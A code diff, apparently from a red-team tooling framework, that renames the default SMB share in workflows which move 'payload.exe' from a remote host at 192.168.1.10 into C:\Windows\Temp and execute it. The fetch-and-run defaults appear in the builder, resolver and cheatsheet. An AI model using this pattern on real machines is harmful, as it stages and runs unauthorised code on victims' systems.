@@ -804,7 +804,7 @@ class IRCopyThenRunTemplate(WorkflowTemplate):
 
 
 def build_move_then_run_workflow(
-    src_path: str = r"\\192.168.1.10\kalismb\payload.exe",
+    src_path: str = r"\\192.168.1.10\share\payload.exe",
     dst_path: str = r"C:\Windows\Temp\payload.exe",
     exit_strategy: ExitStrategy = ExitStrategy.EXIT_PROCESS,
 ) -> Workflow:
@@ -865,7 +865,7 @@ class IRMoveThenRunTemplate(WorkflowTemplate):
     def _resolve_workflow(self, config: TemplateConfig) -> Workflow:
         strategy = _parse_exit_strategy(config.exit_strategy)
         return build_move_then_run_workflow(
-            src_path=config.src_path or r"\\192.168.1.10\kalismb\payload.exe",
+            src_path=config.src_path or r"\\192.168.1.10\share\payload.exe",
             dst_path=config.dst_path or r"C:\Windows\Temp\payload.exe",
             exit_strategy=strategy,
         )
@@ -873,7 +873,7 @@ class IRMoveThenRunTemplate(WorkflowTemplate):
     def cheatsheet(self, config: TemplateConfig) -> list[tuple[str, str]]:
         return [
             ("Source path (moved, not copied)",
-             config.src_path or r"\\192.168.1.10\kalismb\payload.exe"),
+             config.src_path or r"\\192.168.1.10\share\payload.exe"),
             ("Destination path (also executed)",
              config.dst_path or r"C:\Windows\Temp\payload.exe"),
         ]
